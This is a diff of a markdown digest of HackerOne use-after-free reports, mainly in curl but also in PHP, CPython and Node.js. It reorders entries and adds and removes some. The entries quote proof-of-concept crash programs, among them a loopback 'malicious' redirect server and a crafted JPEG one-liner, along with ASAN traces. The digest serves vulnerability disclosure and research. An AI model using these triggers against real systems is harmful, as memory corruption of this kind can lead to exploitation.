@@ -21,6 +21,34 @@ Source: `hackerone/reports/2019/151043.md` (https://hackerone.com/reports/151043
             }
 ```
 
+## #172562 LZMADecompressor.decompress Use After Free — ibb — $1,500 — Memory Corruption - Generic
+Source: `hackerone/reports/2016/172562.md` (https://hackerone.com/reports/172562)
+
+```
+    char input_buffer_in_use;
+    PyObject *result;
+    lzma_stream *lzs = &d->lzs;
+```
+
+```
+    /* Prepend unconsumed input if necessary */
+    if (lzs->next_in != NULL) {
+        [...]
+    }
+    else {
+        lzs->next_in = data;
+        lzs->avail_in = len;
+        input_buffer_in_use = 0;
+    }
+```
+
+```
+    result = decompress_buf(d, max_length);
+    if(result == NULL)
+        return NULL;
+    [...]
+```
+
 ## #478367 efree() on uninitialized Heap data in imagescale leads to use-after-free — ibb — $1,500 — Use After Free
 Source: `hackerone/reports/2020/478367.md` (https://hackerone.com/reports/478367)
 
@@ -50,34 +78,6 @@ if (overflow2(line_length, sizeof(ContributionType))) {
 
 ```
                 gdFree(res->ContribRow[i].Weights);
-```
-
-## #172562 LZMADecompressor.decompress Use After Free — ibb — $1,500 — Memory Corruption - Generic
-Source: `hackerone/reports/2016/172562.md` (https://hackerone.com/reports/172562)
-
-```
-    char input_buffer_in_use;
-    PyObject *result;
-    lzma_stream *lzs = &d->lzs;
-```
-
-```
-    /* Prepend unconsumed input if necessary */
-    if (lzs->next_in != NULL) {
-        [...]
-    }
-    else {
-        lzs->next_in = data;
-        lzs->avail_in = len;
-        input_buffer_in_use = 0;
-    }
-```
-
-```
-    result = decompress_buf(d, max_length);
-    if(result == NULL)
-        return NULL;
-    [...]
 ```
 
 ## #109175 Use After Free in sortWithSortKeys() — ibb — $1,000 — Memory Corruption - Generic
@@ -588,6 +588,49 @@ case CURLOPT_REFERER:
     break;
 ```
 
+## #3279804 Stack use-after-scope in HTTP/3 POST request processing via CURLOPT_POSTFIELDS — curl — - — Use After Free
+Source: `hackerone/reports/2025/3279804.md` (https://hackerone.com/reports/3279804)
+
+```
+  export CC=clang
+  export CFLAGS="-O1 -g -fsanitize=address,undefined"
+  ./configure --with-openssl --with-nghttp2 --with-nghttp3 --with-ngtcp2
+  make
+```
+
+```
+  // http3_crash_poc.c
+  #include <curl/curl.h>
+  #include <string.h>
+
+  int main() {
+      CURL *curl = curl_easy_init();
+
+      // Stack-allocated buffer that goes out of scope
+      {
+          char body_data[257];
+          memset(body_data, 'A', 256);
+          body_data[256] = '\0';
+
+          curl_easy_setopt(curl, CURLOPT_URL, "https://example.com/");
+          curl_easy_setopt(curl, CURLOPT_HTTP_VERSION, CURL_HTTP_VERSION_3);
+          curl_easy_setopt(curl, CURLOPT_POST, 1L);
+          curl_easy_setopt(curl, CURLOPT_POSTFIELDS, body_data); // Vulnerable call
+          curl_easy_setopt(curl, CURLOPT_TIMEOUT_MS, 50L);
+      } // body_data goes out of scope here
+
+      // libcurl accesses invalid memory during transfer
+      curl_easy_perform(curl);
+      curl_easy_cleanup(curl);
+      return 0;
+  }
+```
+
+```
+  clang -fsanitize=address http3_crash_poc.c -lcurl -o poc
+  ./poc
+```
+
 ## #988103 Node.js: use-after-free in TLSWrap — nodejs — - — Use After Free
 Source: `hackerone/reports/2021/988103.md` (https://hackerone.com/reports/988103)
 
@@ -654,49 +697,6 @@ READ of size 8 at 0x608000011138 thread T0
     #6 0x16faa47 in void node::StreamBase::JSMethod<&(node::StreamBase::Writev(v8::FunctionCallbackInfo<v8::Value> const&))>(v8::FunctionCallbackInfo<v8::Value> const&) /pwd/out/../src/stream_base.cc:468:29
     #7 0x1caf642 in v8::internal::FunctionCallbackArguments::Call(v8::internal::CallHandlerInfo) /pwd/out/../deps/v8/src/api/api-arguments-inl.h:158:3
     #8 0
-```
-
-## #3279804 Stack use-after-scope in HTTP/3 POST request processing via CURLOPT_POSTFIELDS — curl — - — Use After Free
-Source: `hackerone/reports/2025/3279804.md` (https://hackerone.com/reports/3279804)
-
-```
-  export CC=clang
-  export CFLAGS="-O1 -g -fsanitize=address,undefined"
-  ./configure --with-openssl --with-nghttp2 --with-nghttp3 --with-ngtcp2
-  make
-```
-
-```
-  // http3_crash_poc.c
-  #include <curl/curl.h>
-  #include <string.h>
-
-  int main() {
-      CURL *curl = curl_easy_init();
-
-      // Stack-allocated buffer that goes out of scope
-      {
-          char body_data[257];
-          memset(body_data, 'A', 256);
-          body_data[256] = '\0';
-
-          curl_easy_setopt(curl, CURLOPT_URL, "https://example.com/");
-          curl_easy_setopt(curl, CURLOPT_HTTP_VERSION, CURL_HTTP_VERSION_3);
-          curl_easy_setopt(curl, CURLOPT_POST, 1L);
-          curl_easy_setopt(curl, CURLOPT_POSTFIELDS, body_data); // Vulnerable call
-          curl_easy_setopt(curl, CURLOPT_TIMEOUT_MS, 50L);
-      } // body_data goes out of scope here
-
-      // libcurl accesses invalid memory during transfer
-      curl_easy_perform(curl);
-      curl_easy_cleanup(curl);
-      return 0;
-  }
-```
-
-```
-  clang -fsanitize=address http3_crash_poc.c -lcurl -o poc
-  ./poc
 ```
 
 ## #3022041 Use after free (read) in curl_multi_perform with DoH and Proxy options, and resolve timeouts — curl — - — Use After Free
@@ -1035,6 +1035,16 @@ AddressSanitizer:DEADLYSIGNAL
                               size_t nitems, void *userdata)
 ```
 
+## #4265852 heap-use-after-free in HSTS cache save via reentrant HSTS write callback — curl — - — Use After Free
+Source: `hackerone/reports/2026/4265852.md` (https://hackerone.com/reports/4265852)
+
+```
+curl 8.18.0 (x86_64-pc-linux-gnu) libcurl/8.18.0 OpenSSL/3.5.5 zlib/1.3.1 brotli/1.2.0 zstd/1.5.7 libidn2/2.3.8 libpsl/0.21.2 libssh2/1.11.1 nghttp2/1.68.0 librtmp/2.3 mit-krb5/1.22.1 OpenLDAP/2.6.10
+Release-Date: 2026-01-07, security patched: 8.18.0-1ubuntu2.8
+Protocols: dict file ftp ftps gopher gophers http https imap imaps ipfs ipns ldap ldaps mqtt pop3 pop3s rtmp rtsp scp sftp smb smbs smtp smtps telnet tftp ws wss
+Features: alt-svc AsynchDNS brotli GSS-API HSTS HTTP2 HTTPS-proxy IDN IPv6 Kerberos Largefile libz NTLM PSL SPNEGO SSL threadsafe TLS-SRP UnixSockets zstd
+```
+
 ## #3452725 Title: Use-After-Free in cURL Test Suite via Improper Cleanup of Global Handle — curl — - — Use After Free
 Source: `hackerone/reports/2025/3452725.md` (https://hackerone.com/reports/3452725)
 
@@ -1171,6 +1181,53 @@ Source: `hackerone/reports/2026/4033971.md` (https://hackerone.com/reports/40339
     Release-Date: 2026-09-02
     Protocols: dict file ftp gopher http imap ipfs ipns mqtt pop3 rtsp smtp telnet tftp ws
     Features: alt-svc AsynchDNS IPv6 Largefile threadsafe UnixSockets
+```
+
+## #4237284 CVE-2026-125702: failed redirect another protocol upload UAF — curl — - — Use After Free
+Source: `hackerone/reports/2026/4237284.md` (https://hackerone.com/reports/4237284)
+
+```
+#include <curl/curl.h>
+#include <arpa/inet.h>
+#include <stdio.h>
+#include <string.h>
+#include <unistd.h>
+static char form[1 << 20];
+static size_t rd(char *p, size_t s, size_t n, void *u) { static int done; return done++ ? 0 : (memcpy(p, "new\n", 4), 4); }
+int main(void) {
+  struct sockaddr_in a = { AF_INET, htons(23601), { htonl(INADDR_LOOPBACK) } };
+  int l = socket(AF_INET, SOCK_STREAM, 0), one = 1;
+  int rb = 2304; setsockopt(l, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one)); setsockopt(l, SOL_SOCKET, SO_RCVBUF, &rb, sizeof(rb)); bind(l, (void *)&a, sizeof(a)); listen(l, 1);
+  if(!fork()) { /* malicious HTTP server: read part of the POST body, answer one 307 with two Location headers */
+    char buf[65536]; size_t got = 0; ssize_t n; int c = accept(l, NULL, NULL);
+    while(got < 70000 && (n = read(c, buf, sizeof(buf))) > 0) got += n;
+    dprintf(c, "HTTP/1.1 307 T\r\nLocation: /a\r\nLocation: /b\r\nContent-Length: 0\r\n\r\n"); sleep(2); _exit(0); }
+  struct curl_httppost *post = NULL, *last = NULL;
+  CURL *e = curl_easy_init();
+  memset(form, 'P', sizeof(form));
+  curl_formadd(&post, &last, CURLFORM_COPYNAME, "f", CURLFORM_PTRCONTENTS, form, CURLFORM_CONTENTSLENGTH, (long)sizeof(form), CURLFORM_END);
+  curl_easy_setopt(e, CURLOPT_URL, "http://127.0.0.1:23601/");
+  curl_easy_setopt(e, CURLOPT_HTTPPOST, post);
+  curl_easy_setopt(e, CURLOPT_FOLLOWLOCATION, 1L);
+  printf("post: %d\n", (int)curl_easy_perform(e));
+  curl_easy_setopt(e, CURLOPT_HTTPPOST, NULL); /* done with the fo
+```
+
+```
+ERROR: AddressSanitizer: heap-use-after-free, READ of size 8
+    #0 readback_part lib/mime.c:835
+    #1 Curl_mime_read lib/mime.c:1572
+    #3 Curl_client_read lib/sendf.c:1240
+    #4 file_upload lib/file.c:369
+freed by thread T0 here:
+    #1 setopt_pointers lib/setopt.c:1456
+    #4 main poc.c:24
+```
+
+```
+    char buf[65536]; size_t got = 0; ssize_t n; int c = accept(l, NULL, NULL);
+    while(got < 70000 && (n = read(c, buf, sizeof(buf))) > 0) got += n;
+    dprintf(c, "HTTP/1.1 307 T\r\nLocation: /a\r\nLocation: /b\r\nContent-Length: 0\r\n\r\n"); sleep(2); _exit(0); }
 ```
 
 ## #3355213 Use-after-free when POST body buffer is freed before transfer — curl — - — Use After Free
@@ -1339,58 +1396,6 @@ curl_easy_setopt(easy, CURLOPT_SHARE, sh);
 curl_multi_setopt(multi, CURLMOPT_PUSHFUNCTION, push_cb);  /* returns CURL_PUSH_OK */
 ```
 
-## #371135 CVE-2018-12882: heap-use-after-free in PHP 7.2 through 7.2.6, possible 7.2.7 — ibb — - — Use After Free
-Source: `hackerone/reports/2018/371135.md` (https://hackerone.com/reports/371135)
-
-```
-USE_ZEND_ALLOC=0 ./php-e147eb2 -r 'exif_read_data(file_get_contents("/full/path/to/test.jpg"));'
-
-echo "Lw==" | base64 -d > test.jpg
-
-od -tx1 test.jpg
-0000000 2f
-0000001
-```
-
-```
-==15865==ERROR: AddressSanitizer: heap-use-after-free on address 0x611000000ad0 at pc 0x0000013d8100 bp 0x7fff9778bda0 sp 0x7fff9778bd98
-READ of size 8 at 0x611000000ad0 thread T0
-    #0 0x13d80ff in _php_stream_free /root/php-7.2.6/main/streams/streams.c:373:13
-    #1 0xe4a08f in exif_read_from_file /root/php-7.2.6/ext/exif/exif.c:4411:2
-    #2 0xe4a08f in zif_exif_read_data /root/php-7.2.6/ext/exif/exif.c:4482
-    #3 0x18692f5 in ZEND_DO_ICALL_SPEC_RETVAL_UNUSED_HANDLER /root/php-7.2.6/Zend/zend_vm_execute.h:573:2
-    #4 0x1683367 in execute_ex /root/php-7.2.6/Zend/zend_vm_execute.h:59723:7
-    #5 0x1683aa5 in zend_execute /root/php-7.2.6/Zend/zend_vm_execute.h:63760:2
-    #6 0x14fdb5c in zend_eval_stringl /root/php-7.2.6/Zend/zend_execute_API.c:1082:4
-    #7 0x14fe3a7 in zend_eval_stringl_ex /root/php-7.2.6/Zend/zend_execute_API.c:1123:11
-    #8 0x14fe3a7 in zend_eval_string_ex /root/php-7.2.6/Zend/zend_execute_API.c:1134
-    #9 0x196fd32 in do_cli /root/php-7.2.6/sapi/cli/php_cli.c:1042:8
-    #10 0x196dd4f in main /root/php-7.2.6/sapi/cli/php_cli.c:1404:18
-    #11 0x7fb432b3382f in __libc_start_main /build/glibc-Cl5G7W/glibc-2.23/csu/../csu/libc-start.c:291
-    #12 0x43bd68 in _start (/root/php-7.2.6/sapi/cli/php+0x43bd68)
-
-0x611000000ad0 is located 144 bytes inside of 224-byte region [0x611000000a40,0x611000000b20)
-freed by thread T0 here:
-    #0 0x4e2c32 in free /b/build/slave/linux_upload_clang/build/src/third_party/llvm/compiler-rt/lib/asan/asan_malloc_linux.cc:78:3
- 
-```
-
-```
-    #0 0x13d80ff in _php_stream_free /root/php-7.2.6/main/streams/streams.c:373:13
-    #1 0xe4a08f in exif_read_from_file /root/php-7.2.6/ext/exif/exif.c:4411:2
-    #2 0xe4a08f in zif_exif_read_data /root/php-7.2.6/ext/exif/exif.c:4482
-    #3 0x18692f5 in ZEND_DO_ICALL_SPEC_RETVAL_UNUSED_HANDLER /root/php-7.2.6/Zend/zend_vm_execute.h:573:2
-    #4 0x1683367 in execute_ex /root/php-7.2.6/Zend/zend_vm_execute.h:59723:7
-    #5 0x1683aa5 in zend_execute /root/php-7.2.6/Zend/zend_vm_execute.h:63760:2
-    #6 0x14fdb5c in zend_eval_stringl /root/php-7.2.6/Zend/zend_execute_API.c:1082:4
-    #7 0x14fe3a7 in zend_eval_stringl_ex /root/php-7.2.6/Zend/zend_execute_API.c:1123:11
-    #8 0x14fe3a7 in zend_eval_string_ex /root/php-7.2.6/Zend/zend_execute_API.c:1134
-    #9 0x196fd32 in do_cli /root/php-7.2.6/sapi/cli/php_cli.c:1042:8
-    #10 0x196dd4f in main /root/php-7.2.6/sapi/cli/php_cli.c:1404:18
-    #11 0x7fb432b3382f in __libc_start_main /build/glibc-Cl5G7W/glibc-2.23/csu/../csu/libc-start.c:291
-    #12 0x43bd68 in _start (/root/php-7.2.6/sapi/cli/php+0x43bd68)
-```
-
 ## #3823985 Use-after-free in `mev_forget_socket` when `curl_easy_pause()` is called from a `CURL_POLL_REMOVE` socket callback (incomplete fix of CVE-2026-9080) — curl — - — Use After Free
 Source: `hackerone/reports/2026/3823985.md` (https://hackerone.com/reports/3823985)
 
@@ -1497,6 +1502,58 @@ int main(void) {
 ```
 docker build -t uaf-001 .
 docker run --rm uaf-001
+```
+
+## #371135 CVE-2018-12882: heap-use-after-free in PHP 7.2 through 7.2.6, possible 7.2.7 — ibb — - — Use After Free
+Source: `hackerone/reports/2018/371135.md` (https://hackerone.com/reports/371135)
+
+```
+USE_ZEND_ALLOC=0 ./php-e147eb2 -r 'exif_read_data(file_get_contents("/full/path/to/test.jpg"));'
+
+echo "Lw==" | base64 -d > test.jpg
+
+od -tx1 test.jpg
+0000000 2f
+0000001
+```
+
+```
+==15865==ERROR: AddressSanitizer: heap-use-after-free on address 0x611000000ad0 at pc 0x0000013d8100 bp 0x7fff9778bda0 sp 0x7fff9778bd98
+READ of size 8 at 0x611000000ad0 thread T0
+    #0 0x13d80ff in _php_stream_free /root/php-7.2.6/main/streams/streams.c:373:13
+    #1 0xe4a08f in exif_read_from_file /root/php-7.2.6/ext/exif/exif.c:4411:2
+    #2 0xe4a08f in zif_exif_read_data /root/php-7.2.6/ext/exif/exif.c:4482
+    #3 0x18692f5 in ZEND_DO_ICALL_SPEC_RETVAL_UNUSED_HANDLER /root/php-7.2.6/Zend/zend_vm_execute.h:573:2
+    #4 0x1683367 in execute_ex /root/php-7.2.6/Zend/zend_vm_execute.h:59723:7
+    #5 0x1683aa5 in zend_execute /root/php-7.2.6/Zend/zend_vm_execute.h:63760:2
+    #6 0x14fdb5c in zend_eval_stringl /root/php-7.2.6/Zend/zend_execute_API.c:1082:4
+    #7 0x14fe3a7 in zend_eval_stringl_ex /root/php-7.2.6/Zend/zend_execute_API.c:1123:11
+    #8 0x14fe3a7 in zend_eval_string_ex /root/php-7.2.6/Zend/zend_execute_API.c:1134
+    #9 0x196fd32 in do_cli /root/php-7.2.6/sapi/cli/php_cli.c:1042:8
+    #10 0x196dd4f in main /root/php-7.2.6/sapi/cli/php_cli.c:1404:18
+    #11 0x7fb432b3382f in __libc_start_main /build/glibc-Cl5G7W/glibc-2.23/csu/../csu/libc-start.c:291
+    #12 0x43bd68 in _start (/root/php-7.2.6/sapi/cli/php+0x43bd68)
+
+0x611000000ad0 is located 144 bytes inside of 224-byte region [0x611000000a40,0x611000000b20)
+freed by thread T0 here:
+    #0 0x4e2c32 in free /b/build/slave/linux_upload_clang/build/src/third_party/llvm/compiler-rt/lib/asan/asan_malloc_linux.cc:78:3
+ 
+```
+
+```
+    #0 0x13d80ff in _php_stream_free /root/php-7.2.6/main/streams/streams.c:373:13
+    #1 0xe4a08f in exif_read_from_file /root/php-7.2.6/ext/exif/exif.c:4411:2
+    #2 0xe4a08f in zif_exif_read_data /root/php-7.2.6/ext/exif/exif.c:4482
+    #3 0x18692f5 in ZEND_DO_ICALL_SPEC_RETVAL_UNUSED_HANDLER /root/php-7.2.6/Zend/zend_vm_execute.h:573:2
+    #4 0x1683367 in execute_ex /root/php-7.2.6/Zend/zend_vm_execute.h:59723:7
+    #5 0x1683aa5 in zend_execute /root/php-7.2.6/Zend/zend_vm_execute.h:63760:2
+    #6 0x14fdb5c in zend_eval_stringl /root/php-7.2.6/Zend/zend_execute_API.c:1082:4
+    #7 0x14fe3a7 in zend_eval_stringl_ex /root/php-7.2.6/Zend/zend_execute_API.c:1123:11
+    #8 0x14fe3a7 in zend_eval_string_ex /root/php-7.2.6/Zend/zend_execute_API.c:1134
+    #9 0x196fd32 in do_cli /root/php-7.2.6/sapi/cli/php_cli.c:1042:8
+    #10 0x196dd4f in main /root/php-7.2.6/sapi/cli/php_cli.c:1404:18
+    #11 0x7fb432b3382f in __libc_start_main /build/glibc-Cl5G7W/glibc-2.23/csu/../csu/libc-start.c:291
+    #12 0x43bd68 in _start (/root/php-7.2.6/sapi/cli/php+0x43bd68)
 ```
 
 ## #3733934 CURLOPT_HSTS_CTRL disables shared HSTS without share guard — use-after-free and double-free — curl — - — Use After Free
@@ -1640,94 +1697,5 @@ UPDATE poc SET k = k + 5000 WHERE k BETWEEN 20 AND 180;
 
 -- tree_search_next() dereferences freed TREE_ELEMENT* pointers (use-after-free)
 HANDLER poc READ idx NEXT;
-```
-
-## #3911968 Heap use-after-free (write) in mev_forget_socket() via reentrant curl_easy_pause() — incomplete fix for CVE-2026-9080 — curl — - — Use After Free
-Source: `hackerone/reports/2026/3911968.md` (https://hackerone.com/reports/3911968)
-
-```
-    static CURLMcode mev_forget_socket(struct Curl_multi *multi,
-                                       struct Curl_easy *data,
-                                       curl_socket_t s,
-                                       const char *cause)
-    {
-      struct mev_sh_entry *entry = mev_sh_entry_get(&multi->ev.sh_entries, s);
-      int rc = 0;
-```
-
-```
-      if(entry->announced && multi->socket_cb) {
-        mev_in_callback(multi, TRUE);
-        rc = multi->socket_cb(data, s, CURL_POLL_REMOVE,
-                              multi->socket_userp, entry->user_data);
-        mev_in_callback(multi, FALSE);
-        entry->announced = FALSE;   /* <-- UAF: entry may already be freed */
-      }
-```
-
-```
-      mev_sh_entry_kill(multi, s);
-      ...
-    }
-```
-
-## #4030333 CVE-2026-92392: HTTP/2 upload Use-After-Free — curl — - — Use After Free
-Source: `hackerone/reports/2026/4030333.md` (https://hackerone.com/reports/4030333)
-
-```
-wget 'https://curl.se/download/curl-8.22.0.tar.gz'
-sha1sum curl-8.22.0.tar.gz # should be 284e444b67f676a281906cfc86e9672780555cd4
-tar xf curl-8.22.0.tar.gz
-mkdir build ; cd build
-# build with ASAN enabled
-CC=clang CFLAGS="-O2 -g -fsanitize=address"" LDFLAGS="-Wl,-rpath,/opt/curl-release/lib" \
-    ../curl-8.22.0/configure --prefix=/opt/curl-release \
-      --enable-static --enable-shared --disable-docs --disable-manual \
-      --with-openssl --with-zlib --with-brotli --with-zstd --with-libidn2 \
-      --with-nghttp2 --with-libpsl --with-libssh2 --with-gssapi \
-      --enable-ldap --enable-ldaps --enable-websockets --enable-mqtt --enable-ipfs \
-      --enable-ntlm --enable-smb --enable-httpsig --enable-httpsrr --enable-ssls-export \
-    && make -j"$(nproc)"
-# make an example file for uploading that satisfies the conditions for the UAF
-cat ../docs/*.md > sample_docs.md
-# start the malicious server, see attached evil-server.py
- python3 evil-server.py &
-# we use --insecure because the server's cert is self signed, not necessary to trigger the bug.
-# This should result in an ASAN UAF crash
-./src/curl --insecure -T ./sample_docs.md https://127.0.0.1:19170/x
-```
-
-```
-PHASE 1: upload starts
-Curl_req_send()                                 request.c:380    request head + first body bytes -> req.sendbuf
-└─ req_flush() -> ... -> cf_h2_send()           http2.c:2197     no stream yet
-   └─ h2_submit()                               http2.c:2062
-      ├─ http2_data_setup()                     http2.c:361      streams[mid] created
-      └─ nghttp2_submit_request(..., data)      http2.c:2133     stream 1 -> data      <- pointer #1 stored
-
-PHASE 2: upload stalls (server can do this by not granting flow-control window)
-multistate_performing() -> Curl_sendrecv()      multi.c:2029 -> transfer.c:354
-└─ sendrecv_ul() -> Curl_req_send_more()        transfer.c:340 -> request.c:458
-   ├─ add_from_client()                         request.c:351    read file -> req.sendbuf (64 KB)
-   └─ req_flush() -> ... -> cf_h2_send()        http2.c:2197
-      └─ cf_h2_body_send()                                       -> stream->sendbuf
-         └─ req_body_read_callback()            http2.c:1577     window is 0 -> NGHTTP2_ERR_DEFERRED (:1625)
-   => stream->sendbuf full, req.sendbuf full, nothing moves      <- leftover bytes now parked in req.sendbuf
-
-PHASE 3: server sends HEADERS(200) + RST_STREAM(HTTP_1_1_REQUIRED)
-multistate_performing()                         multi.c:2029
-├─ result = Curl_sendrecv()                     multi.c:2043 -> transfer.c:354
-│  └─ sendrecv_dl()                             transfer.c:220
-│     ├─ result = xfer_recv_resp()              transfer.c:
-```
-
-```
-    ../curl-8.22.0/configure --prefix=/opt/curl-release \
-      --enable-static --enable-shared --disable-docs --disable-manual \
-      --with-openssl --with-zlib --with-brotli --with-zstd --with-libidn2 \
-      --with-nghttp2 --with-libpsl --with-libssh2 --with-gssapi \
-      --enable-ldap --enable-ldaps --enable-websockets --enable-mqtt --enable-ipfs \
-      --enable-ntlm --enable-smb --enable-httpsig --enable-httpsrr --enable-ssls-export \
-    && make -j"$(nproc)"
 ```
 
